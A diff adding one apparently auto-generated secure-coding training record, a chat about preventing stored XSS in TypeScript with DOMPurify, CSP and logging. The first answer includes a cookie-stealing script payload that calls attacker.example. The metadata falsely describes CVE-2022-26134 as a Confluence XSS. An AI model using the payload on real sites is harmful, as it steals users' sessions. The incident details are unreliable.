@@ -1,0 +1,64 @@
+{
+  "id": "v2-upgraded-20260126200447188976",
+  "metadata": {
+    "lang": "typescript",
+    "category": "injection",
+    "subcategory": "xss",
+    "technique": "DOMPurify integration",
+    "owasp_2021": "A03:2021-Injection",
+    "cwe": "CWE-79",
+    "severity": "CRITICAL",
+    "complexity": "moderate",
+    "created": "2025-12-03",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2022-26134",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM01: Prompt Injection",
+    "owasp_2021_original": "A03:2021-Injection",
+    "upgraded_to_v3": "2026-01-26",
+    "id_regenerated": true,
+    "original_id": "xss-000001",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "Atlassian Confluence Server and Data Center XSS (CVE-2022-26134) enabling remote code execution via malicious input rendered in the browser",
+    "impact": "Thousands of Confluence servers exposed; attackers achieved full system compromise and data theft worth tens of millions of dollars in incident response and remediation costs",
+    "attack_vector": "User-controlled input reflected into HTML pages without proper sanitization allowed attackers to inject arbitrary JavaScript and pivot to remote code execution on the server",
+    "business_impact": "Data exfiltration, potential source code theft, credential compromise, and prolonged downtime for internal collaboration tools",
+    "cve": "CVE-2022-26134",
+    "year": 2022
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "If I need to render user comments as HTML in a TypeScript frontend, is it safe to just set innerHTML? How should I handle this?"
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "Directly assigning untrusted user input to `innerHTML` is dangerous because it can lead to cross-site scripting (XSS). You should sanitize content with a well-maintained library like DOMPurify and apply additional defenses.\n\n**VULNERABLE CODE**:\n\n```typescript\n// xss-vulnerable-comments.ts\n\ntype Comment = {\n  id: number;\n  author: string;\n  contentHtml: string; // stored \"rich text\" from users\n};\n\nconst comments: Comment[] = [\n  {\n    id: 1,\n    author: \"alice\",\n    // Attacker can submit arbitrary HTML/JS here\n    contentHtml: localStorage.getItem(\"latestComment\") || \"<p>Hello!</p>\"\n  }\n];\n\nfunction renderComments(containerId: string): void {\n  const container = document.getElementById(containerId);\n  if (!container) {\n    throw new Error(\"Container not found\");\n  }\n\n  container.innerHTML = \"\";\n\n  comments.forEach((comment) => {\n    const wrapper = document.createElement(\"div\");\n    wrapper.className = \"comment\";\n\n    // \u274c Directly injecting untrusted HTML into the DOM\n    wrapper.innerHTML = `\n      <h4>${comment.author}</h4>\n      <div class=\"content\">${comment.contentHtml}</div>\n    `;\n\n    container.appendChild(wrapper);\n  });\n}\n\n// Example: called on page load\nrenderComments(\"comments-container\");\n```\n\n**Attack Payload** (stored XSS via comment box):\n```html\n<script>\n  fetch('https://attacker.example/steal?cookie=' + encodeURIComponent(document.cookie));\n</script>\n```\n\n**Why This Is Dangerous**:\n- Any visitor viewing the page will execute the attacker's JavaScript in their browser.\n- The malicious code can steal session cookies, CSRF tokens, or perform actions on behalf of the user.\n- Because it's stored XSS, the payload persists and impacts all users who load the compromised content.\n\n**SECURE VERSION**:\n\n```typescript\n// xss-secure-comments.ts\n\nimport DOMPurify from \"dompurify\";\n\ntype Comment = {\n  id: number;\n  author: string;\n  contentHtml: string; // still allows rich text but must be sanitized\n};\n\nconst comments: Comment[] = [\n  {\n    id: 1,\n    author: \"alice\",\n    contentHtml: localStorage.getItem(\"latestComment\") || \"<p>Hello!</p>\"\n  }\n];\n\nfunction sanitizeComment(html: string): string {\n  // PRIMARY DEFENSE: Sanitize with DOMPurify\n  const sanitized = DOMPurify.sanitize(html, {\n    ALLOWED_TAGS: [\n      \"b\",\n      \"i\",\n      \"em\",\n      \"strong\",\n      \"u\",\n      \"p\",\n      \"br\",\n      \"ul\",\n      \"ol\",\n      \"li\",\n      \"span\"\n    ],\n    ALLOWED_ATTR: [\"class\", \"style\"],\n    // Disallow any event handlers and dangerous URLs by default\n  });\n  return sanitized;\n}\n\nfunction escapeText(text: string): string {\n  // DEFENSE IN DEPTH: Escape non-HTML fields that don't need HTML\n  const div = document.createElement(\"div\");\n  div.innerText = text;\n  return div.innerHTML;\n}\n\nfunction renderComments(containerId: string): void {\n  const container = document.getElementById(containerId);\n  if (!container) {\n    console.error(\"Container not found\", { containerId });\n    return; // Fail safely without rendering\n  }\n\n  container.innerHTML = \"\";\n\n  comments.forEach((comment) => {\n    const wrapper = document.createElement(\"div\");\n    wrapper.className = \"comment\";\n\n    const authorHtml = escapeText(comment.author);\n    const safeContent = sanitizeComment(comment.contentHtml);\n\n    // Still uses innerHTML, but only with sanitized / escaped content\n    wrapper.innerHTML = `\n      <h4>${authorHtml}</h4>\n      <div class=\"content\">${safeContent}</div>\n    `;\n\n    container.appendChild(wrapper);\n  });\n}\n\n// Example usage\ntry {\n  renderComments(\"comments-container\");\n} catch (e) {\n  console.error(\"Failed to render comments\", e);\n}\n```\n\n**Key Security Controls**:\n- **DOMPurify sanitization**: Uses a battle-tested library to strip dangerous tags, attributes, and scripts from user HTML.\n- **Context-appropriate escaping**: Escapes plain text fields like `author` so they can never break out of their intended context.\n- **Safe error handling & logging**: Avoids throwing unhandled errors into the UI, logs issues for debugging, and fails closed instead of rendering partially unsafe content."
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What if I need to allow some richer HTML like links and images, and I'm using a modern TypeScript SPA framework in production? How do I safely integrate DOMPurify, CSP, and logging there?"
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "In a production SPA, you should centralize HTML sanitization, combine DOMPurify with a strict Content Security Policy (CSP), and add robust logging, rate limiting, and environment-aware configuration.\n\n**PRODUCTION PATTERN**:\n\n```typescript\n// secure-rich-content.tsx\n// Example React + TypeScript production-ready pattern\n\nimport React, { useMemo } from \"react\";\nimport DOMPurify, { Config as DomPurifyConfig } from \"dompurify\";\n\n// Environment-aware flags\nconst IS_PROD: boolean = process.env.NODE_ENV === \"production\";\n\n// Centralized DOMPurify configuration\ntype SanitizationProfile = \"basic\" | \"rich\";\n\nconst DOMPURIFY_CONFIGS: Record<SanitizationProfile, DomPurifyConfig> = {\n  basic: {\n    ALLOWED_TAGS: [\"b\", \"i\", \"em\", \"strong\", \"u\", \"p\", \"br\", \"ul\", \"ol\", \"li\", \"span\"],\n    ALLOWED_ATTR: [\"class\", \"style\"],\n  },\n  rich: {\n    ALLOWED_TAGS: [\n      \"b\",\n      \"i\",\n      \"em\",\n      \"strong\",\n      \"u\",\n      \"p\",\n      \"br\",\n      \"ul\",\n      \"ol\",\n      \"li\",\n      \"span\",\n      \"a\",\n      \"img\",\n      \"code\",\n      \"pre\"\n    ],\n    ALLOWED_ATTR: [\"class\", \"style\", \"href\", \"title\", \"alt\", \"src\"],\n    ALLOW_DATA_ATTR: false,\n    FORBID_TAGS: [\"style\", \"script\"],\n    FORBID_ATTR: [\"onerror\", \"onload\", \"onclick\"],\n  },\n};\n\nfunction sanitizeHtml(html: string, profile: SanitizationProfile = \"rich\"): string {\n  const config = DOMPURIFY_CONFIGS[profile];\n  const start = performance.now();\n\n  const sanitized = DOMPurify.sanitize(html, config);\n\n  const duration = performance.now() - start;\n  if (duration > 10 && !IS_PROD) {\n    console.warn(\"Sanitization took longer than expected\", { duration });\n  }\n\n  // Basic anomaly logging in dev; in prod send to monitoring endpoint\n  if (sanitized.length < html.length - 20 && IS_PROD) {\n    // Large difference means many dangerous things were stripped\n    fetch(\"/api/security/log-xss\", {\n      method: \"POST\",\n      headers: { \"Content-Type\": \"application/json\" },\n      body: JSON.stringify({\n        event: \"xss_sanitization_trimmed_content\",\n        originalLength: html.length,\n        sanitizedLength: sanitized.length,\n        timestamp: new Date().toISOString(),\n      }),\n      keepalive: true,\n    }).catch(() => {\n      // Fail quietly; don't break rendering if logging fails\n    });\n  }\n\n  return sanitized;\n}\n\ninterface RichContentProps {\n  html: string;\n  profile?: SanitizationProfile;\n  maxLength?: number;\n}\n\nexport const RichContent: React.FC<RichContentProps> = ({ html, profile = \"rich\", maxLength = 5000 }) => {\n  // Rate limiting per render (very simple example)\n  if (html.length > maxLength) {\n    console.error(\"RichContent: input too large\", { length: html.length });\n    return <div className=\"content-error\">Content too large to display.</div>;\n  }\n\n  const safeHtml = useMemo(() => sanitizeHtml(html, profile), [html, profile]);\n\n  return (\n    <div\n      className=\"rich-content\"\n      // React-idiomatic \"dangerouslySetInnerHTML\" but only with sanitized HTML\n      dangerouslySetInnerHTML={{ __html: safeHtml }}\n    />\n  );\n};\n\n// Example of setting HTTP security headers (server-side pseudo-code)\n// Express middleware example (Node.js/TypeScript)\n/*\nimport helmet from \"helmet\";\n\napp.use(\n  helmet({\n    contentSecurityPolicy: {\n      useDefaults: true,\n      directives: {\n        \"default-src\": [\"'self'\"],\n        \"script-src\": [\"'self'\"], // ideally with nonces or hashes\n        \"img-src\": [\"'self'\", \"data:\"],\n        \"object-src\": [\"'none'\"],\n      },\n    },\n  })\n);\n*/\n```\n\n**Defense in Depth Layers**:\n1. **HTML Sanitization with Profiles**:\n   - Code:\n   ```typescript\n   const safeHtml = DOMPurify.sanitize(html, DOMPURIFY_CONFIGS[profile]);\n   ```\n   - Different profiles (`basic`, `rich`) let you finely control which tags/attributes are allowed, enabling links and images while still blocking scripts and event handlers.\n\n2. **Framework-safe Rendering**:\n   - Code:\n   ```typescript\n   <div dangerouslySetInnerHTML={{ __html: safeHtml }} />\n   ```\n   - All `dangerouslySetInnerHTML` or `innerHTML` usage is centralized and always fed sanitized output only; plain text should be rendered without using HTML APIs at all.\n\n3. **Security Headers & Monitoring**:\n   - Code (CSP example):\n   ```typescript\n   helmet({\n     contentSecurityPolicy: {\n       directives: {\n         \"default-src\": [\"'self'\"],\n         \"script-src\": [\"'self'\"],\n         \"img-src\": [\"'self'\", \"data:\"],\n         \"object-src\": [\"'none'\"],\n       },\n     },\n   });\n   ```\n   - Strict CSP helps mitigate the impact of any unexpected HTML execution, while server-side logging endpoints collect signals of potential XSS attempts.\n\n**Additional Protections**:\n- **Environment-specific behavior**: In development, log more verbosely and warn on performance issues; in production, send structured events to a SIEM or monitoring system.\n- **Size limits and rate limiting**: Enforce maximum HTML lengths and, at the API layer, apply per-user and per-IP rate limits to prevent abuse and resource exhaustion.\n- **Audit logging and alerts**: Log when DOMPurify strips significant portions of content or when payloads repeatedly trigger sanitization; set alerts on suspicious spikes to identify active XSS probing or attacks."
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-12-03",
+    "issues": []
+  }
+}
